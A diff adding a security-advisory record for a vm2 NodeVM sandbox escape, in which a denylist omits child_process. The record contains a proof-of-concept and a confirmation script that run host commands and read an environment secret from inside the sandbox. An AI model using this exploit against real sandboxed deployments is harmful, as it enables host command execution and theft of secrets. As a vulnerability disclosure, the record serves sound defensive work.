@@ -1,0 +1,214 @@
+advisory_id: GHSA-pq68-rvw4-xp4r
+datasource_id: github_osv/GHSA-pq68-rvw4-xp4r
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-pq68-rvw4-xp4r/GHSA-pq68-rvw4-xp4r.json
+aliases:
+  - CVE-2026-93605
+summary: |
+  vm2 contains a sandbox escape vulnerability
+  vm2 NodeVM versions before 3.12.1 contain a sandbox escape vulnerability where the DANGEROUS_BUILTINS denylist omits child_process despite blocking other host-spawning modules. Attackers can require child_process and execute arbitrary commands on the host system when NodeVM is configured with builtin:['*'] or explicit child_process allowance.
+
+  This fork hardens `NodeVM` with a `DANGEROUS_BUILTINS` denylist that blocks host‑code‑reaching core modules **even when the sandbox requests `builtin:['*']` or names them explicitly** — the list contains `module`, `worker_threads`, `cluster`, `vm`, `repl`, `inspector`, `process`, `trace_events`, `wasi`, `diagnostics_channel`, `async_hooks`, `perf_hooks`, `v8`, `os`, `dns`, and `test`. It **omits `child_process`** — the single most direct command‑execution primitive. As a result, a sandbox running under `require:{builtin:['*']}` (or the fork's own documented `['*','-http','-net',…]` subtract pattern) can `require('child_process').execSync(...)` and execute arbitrary commands on the host. The omission is internally inconsistent: `cluster` is denied with the explicit rationale "`cluster.fork()` spawns a host child process running attacker‑controlled code," yet `child_process` — which spawns host processes more directly — is not.
+
+  ### Details
+  `lib/builtin.js`:
+  - `DANGEROUS_BUILTINS` (lines **83‑179**) — the Set of denied builtins. `child_process` does not appear anywhere in it.
+  - `isDangerousBuiltin(key)` (lines **185‑195**) — strips `node:` prefixes and applies family‑prefix matching against `DANGEROUS_BUILTINS`. Returns `false` for `child_process`.
+  - `BUILTIN_MODULES` (lines **209‑210**) — the source list that the `'*'` wildcard expands to — is `builtinModules.filter(s => !s.startsWith('internal/') && !s.startsWith('_') && !isDangerousBuiltin(s))`. Because `isDangerousBuiltin('child_process')` is `false`, `child_process` **remains in `'*'`**.
+  - `addDefaultBuiltin` (the explicit‑name path) likewise rejects only `isDangerousBuiltin` names, so `builtin:['child_process']` is admitted as well.
+
+  The module returned is the **real host `child_process`** (default `require.context` is `"host"`), so `execSync`/`exec`/`spawn`/`fork` run with full host authority. The denylist's own comment (lines 42‑44) states these primitives "must NEVER be reachable from the sandbox, even when the user requests `'*'` or explicitly names them" — the invariant `child_process` violates.
+
+  ### PoC
+  ```js
+  const { NodeVM } = require('vm2');
+
+  const r = new NodeVM({ require: { builtin: ['*'] } }).run(`
+    module.exports = require('child_process').execSync('id').toString();
+  `, 'plugin.js');
+
+  console.log(r);   // -> "uid=1000(user) gid=1000(user) groups=..."   host command execution
+  ```
+  Verified results:
+  | config | `require('child_process')` |
+  |---|---|
+  | `{ builtin: ['*'] }` | **RCE** — host `id` + host env read |
+  | `{ builtin: ['*', '-fs'] }` (documented subtract pattern) | **RCE** — subtracting other modules does not remove it |
+  | `{ builtin: ['child_process'] }` | **RCE** — explicit name admitted despite the "never, even if named" invariant |
+  | `{ builtin: ['fs'] }` (control) | denied — `Cannot find module 'child_process'` |
+
+
+  ### Impact
+  Full host RCE — a complete `NodeVM` sandbox escape — for any deployment that runs untrusted code under `require:{builtin:['*']}` or the documented `['*', '-x', …]` subtract pattern (both of which the fork explicitly supports and hardens), or that explicitly allows `child_process` believing the denylist would reject it as it does the other host‑spawning builtins. The attacker controls only their sandboxed script; the exploit is a single `require('child_process')`.
+
+
+  ### builtin-child_process-denylist-gap-rce.js
+  ```js
+  'use strict';
+  // F-006: vm2 NodeVM DANGEROUS_BUILTINS denylist omits `child_process`.
+  // The fork's denylist (lib/builtin.js:83-179) blocks host-code-reaching builtins
+  // even under `builtin:['*']` or explicit naming — module, worker_threads,
+  // cluster, vm, repl, inspector, process, os, dns, v8, test, ... — but NOT
+  // child_process. So `require:{builtin:['*']}` (an allow-all config the fork
+  // explicitly hardens) yields direct host RCE. Attacker controls only the
+  // sandboxed script.
+  const path = require('path');
+  const { NodeVM } = require(path.resolve(__dirname, '..', 'src', 'vm2', 'lib', 'main.js'));
+
+  process.env.HOST_ONLY_SECRET = 'CANARY123';   // host-only; sandbox process stub has env:{}
+
+  function tryConfig(label, opts) {
+    try {
+      const r = new NodeVM({ ...opts, timeout: 2000 }).run(`module.exports = (() => {
+        try {
+          const cp = require('child_process');
+          return {
+            reached: true,
+            id: cp.execSync('id').toString().trim(),
+            hostSecret: cp.execSync('printenv HOST_ONLY_SECRET').toString().trim()
+          };
+        } catch (e) { return { reached: false, err: String(e.message).slice(0, 60) }; }
+      })()`, 'plugin.js');
+      console.log(label, '=>', JSON.stringify(r));
+      return r;
+    } catch (e) { console.log(label, '=> THREW:', e.message.slice(0, 60)); return null; }
+  }
+
+  console.log('--- child_process reachability by NodeVM require config ---');
+  const a = tryConfig("require:{builtin:['*']}        ", { require: { builtin: ['*'] } });
+  const b = tryConfig("require:{builtin:['*','-fs']}  ", { require: { builtin: ['*', '-fs'] } });   // documented subtract pattern
+  const c = tryConfig("require:{builtin:['fs']} (ctl) ", { require: { builtin: ['fs'] } });          // control: not allowed -> denied
+
+  const ok = a && a.reached && /uid=/.test(a.id) && a.hostSecret === 'CANARY123'
+          && b && b.reached
+          && c && c.reached === false;
+  console.log(ok
+    ? "\n>>> CONFIRMED: builtin:['*'] gives host RCE via child_process (denylist gap); control denies it when not allowed"
+    : "\n>>> NOT confirmed");
+  process.exit(ok ? 42 : 1);
+  ```
+impacted_packages:
+  - purl: pkg:npm/vm2
+    affected_versions: vers:npm/<=3.12.0
+    fixed_versions: vers:npm/3.12.1
+    affected_packages:
+      - pkg:npm/vm2@0.1.0
+      - pkg:npm/vm2@0.1.1
+      - pkg:npm/vm2@0.2.0
+      - pkg:npm/vm2@0.2.1
+      - pkg:npm/vm2@0.2.2
+      - pkg:npm/vm2@0.2.3
+      - pkg:npm/vm2@0.2.4
+      - pkg:npm/vm2@1.0.0
+      - pkg:npm/vm2@1.0.1
+      - pkg:npm/vm2@2.0.0
+      - pkg:npm/vm2@2.0.2
+      - pkg:npm/vm2@3.0.0
+      - pkg:npm/vm2@3.0.1
+      - pkg:npm/vm2@3.1.0
+      - pkg:npm/vm2@3.2.0
+      - pkg:npm/vm2@3.3.0
+      - pkg:npm/vm2@3.3.1
+      - pkg:npm/vm2@3.4.0
+      - pkg:npm/vm2@3.4.1
+      - pkg:npm/vm2@3.4.2
+      - pkg:npm/vm2@3.4.3
+      - pkg:npm/vm2@3.4.4
+      - pkg:npm/vm2@3.4.5
+      - pkg:npm/vm2@3.4.6
+      - pkg:npm/vm2@3.5.0
+      - pkg:npm/vm2@3.5.1
+      - pkg:npm/vm2@3.5.2
+      - pkg:npm/vm2@3.6.0
+      - pkg:npm/vm2@3.6.1
+      - pkg:npm/vm2@3.6.2
+      - pkg:npm/vm2@3.6.3
+      - pkg:npm/vm2@3.6.4
+      - pkg:npm/vm2@3.6.5
+      - pkg:npm/vm2@3.6.6
+      - pkg:npm/vm2@3.6.7
+      - pkg:npm/vm2@3.6.8
+      - pkg:npm/vm2@3.6.9
+      - pkg:npm/vm2@3.6.10
+      - pkg:npm/vm2@3.6.11
+      - pkg:npm/vm2@3.7.0
+      - pkg:npm/vm2@3.8.0
+      - pkg:npm/vm2@3.8.1
+      - pkg:npm/vm2@3.8.2
+      - pkg:npm/vm2@3.8.3
+      - pkg:npm/vm2@3.8.4
+      - pkg:npm/vm2@3.9.0
+      - pkg:npm/vm2@3.9.1
+      - pkg:npm/vm2@3.9.2
+      - pkg:npm/vm2@3.9.3
+      - pkg:npm/vm2@3.9.4
+      - pkg:npm/vm2@3.9.5
+      - pkg:npm/vm2@3.9.6
+      - pkg:npm/vm2@3.9.7
+      - pkg:npm/vm2@3.9.8
+      - pkg:npm/vm2@3.9.9
+      - pkg:npm/vm2@3.9.10
+      - pkg:npm/vm2@3.9.11
+      - pkg:npm/vm2@3.9.12
+      - pkg:npm/vm2@3.9.13
+      - pkg:npm/vm2@3.9.14
+      - pkg:npm/vm2@3.9.15
+      - pkg:npm/vm2@3.9.16
+      - pkg:npm/vm2@3.9.17
+      - pkg:npm/vm2@3.9.18
+      - pkg:npm/vm2@3.9.19
+      - pkg:npm/vm2@3.10.0
+      - pkg:npm/vm2@3.10.1
+      - pkg:npm/vm2@3.10.2
+      - pkg:npm/vm2@3.10.3
+      - pkg:npm/vm2@3.10.4
+      - pkg:npm/vm2@3.10.5
+      - pkg:npm/vm2@3.11.0
+      - pkg:npm/vm2@3.11.1
+      - pkg:npm/vm2@3.11.2
+      - pkg:npm/vm2@3.11.3
+      - pkg:npm/vm2@3.11.4
+      - pkg:npm/vm2@3.11.5
+      - pkg:npm/vm2@3.11.6
+      - pkg:npm/vm2@3.11.7
+      - pkg:npm/vm2@3.11.8
+      - pkg:npm/vm2@3.12.0
+    fixed_packages:
+      - pkg:npm/vm2@3.12.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+severities:
+  - score: '10.0'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-pq68-rvw4-xp4r/GHSA-pq68-rvw4-xp4r.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-913
+  - CWE-693
+references:
+  - url: https://github.com/patriksimek/vm2
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-93605
+    reference_type:
+    reference_id: CVE-2026-93605
+  - url: https://github.com/patriksimek/vm2/security/advisories/GHSA-pq68-rvw4-xp4r
+    reference_type: advisory
+    reference_id: GHSA-pq68-rvw4-xp4r
+  - url: https://www.vulncheck.com/advisories/vm2-nodevm-before-3.12.1-remote-code-execution-via-child-process
+    reference_type: advisory
+    reference_id: vm2-nodevm-before-3.12.1-remote-code-execution-via-child-process
+exploits: []
+status: Published
+date_published: '2026-10-07 18:05:00+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '9.0'
+  risk_score: '4.5'
